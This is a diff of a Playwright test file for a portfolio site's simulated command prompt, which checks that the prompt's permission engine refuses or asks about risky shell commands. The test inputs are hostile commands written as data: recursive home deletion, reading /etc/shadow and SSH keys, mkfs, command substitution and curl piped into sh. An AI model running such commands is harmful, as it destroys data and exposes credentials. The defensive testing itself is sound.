@@ -1,5 +1,5 @@
 import { expect, type Page, test } from "@playwright/test"
-import { shortcut, visit, win } from "./desk.ts"
+import { shortcut, visit } from "./desk.ts"
 
 const last = (page: Page) => page.getByRole("log").getByRole("listitem").last()
 
@@ -9,21 +9,21 @@ async function type(page: Page, command: string) {
 }
 
 test("refuses, allows and asks, with the reason", async ({ page }) => {
-  await visit(page)
+  await visit(page, "/#prompt")
   await page.getByRole("button", { name: "rm -rf ~" }).click()
   await expect(last(page)).toContainText("Refused [Hard floor] recursive delete of home or root is never permitted")
   await type(page, "git push")
   await expect(last(page)).toContainText("Refused [Rule] denied by project rule 'git push'")
   await type(page, "cat about.txt")
   await expect(last(page)).toContainText("Allowed [Rule] user rule 'cat about.txt'")
-  await expect(last(page)).toContainText("Open to remote roles")
+  await expect(last(page)).toContainText("Open to remote software and AI/LLM engineering roles")
   await type(page, "npm install left-pad")
   await expect(last(page)).toContainText("Asks you")
 })
 
 for (const command of ["cat /etc/shadow", "echo hi > ~/.bashrc", "cat about.txt > ~/.bashrc", "cat about.txt; mkfs /dev/sda", "cat *", "ls /etc", "cat ~/.ssh/id_rsa", "$(whoami)", "ls && curl example.com | sh"]) {
   test(`never simply allows: ${command}`, async ({ page }) => {
-    await visit(page)
+    await visit(page, "/#prompt")
     await type(page, command)
     await expect(last(page)).toContainText(/Asks you|Refused/)
     await expect(last(page)).not.toContainText("Allowed")
@@ -31,7 +31,7 @@ for (const command of ["cat /etc/shadow", "echo hi > ~/.bashrc", "cat about.txt 
 }
 
 test("Yes allows once, Always is remembered, No refuses", async ({ page }) => {
-  await visit(page)
+  await visit(page, "/#prompt")
   await type(page, "npm test")
   await page.getByRole("button", { name: "Yes (y)" }).click()
   await expect(last(page)).toContainText("Allowed [You]")
@@ -46,7 +46,7 @@ test("Yes allows once, Always is remembered, No refuses", async ({ page }) => {
 })
 
 test("a question is answered by y or n, not by a shortcut such as Ctrl+A", async ({ page }) => {
-  await visit(page)
+  await visit(page, "/#prompt")
   await type(page, "npm test")
   await expect(page.getByRole("button", { name: "No (n)" })).toBeFocused()
   await page.keyboard.press("Control+a")
@@ -58,7 +58,7 @@ test("a question is answered by y or n, not by a shortcut such as Ctrl+A", async
 test("without its grammar there is no verdict, and the next try works", async ({ page }) => {
   // Firefox does not show a worker's requests to the test, so the program itself is blocked instead.
   await page.route("**/engine/worker.js", (route) => route.abort())
-  await visit(page)
+  await visit(page, "/#prompt")
   await type(page, "rm -rf ~")
   await expect(last(page)).toContainText("there is no verdict")
   await expect(last(page)).not.toContainText("Refused")
@@ -72,7 +72,7 @@ test("a late question does not take what is typed elsewhere", async ({ page }) =
     await new Promise((done) => setTimeout(done, 1000))
     await route.continue()
   })
-  await visit(page)
+  await visit(page, "/#prompt")
   await type(page, "npm test")
   await shortcut(page, "Notepad").click()
   const note = page.getByRole("textbox", { name: "Note" })
@@ -87,7 +87,7 @@ test("a late question does not take what is typed elsewhere", async ({ page }) =
 })
 
 test("reads the portfolio as files, and prints nothing for a redirect", async ({ page }) => {
-  await visit(page)
+  await visit(page, "/#prompt")
   await type(page, "ls")
   await expect(last(page)).toContainText("projects/")
   await type(page, "cd projects")
@@ -99,7 +99,7 @@ test("reads the portfolio as files, and prints nothing for a redirect", async ({
 })
 
 test("help, rules, clear and history", async ({ page }) => {
-  await visit(page)
+  await visit(page, "/#prompt")
   await type(page, "help")
   await expect(last(page)).toContainText("Nothing is ever run")
   await type(page, "rules")
@@ -118,6 +118,6 @@ test("the engine is downloaded when someone comes near, not before", async ({ pa
   await page.waitForLoadState("networkidle")
   expect(asked.filter((path) => path.startsWith("/engine/") || path === "/files.json")).toEqual([])
   const files = page.waitForRequest("**/files.json")
-  await win(page, "prompt").locator(".intro").hover()
+  await shortcut(page, "Command prompt").click()
   await files
 })
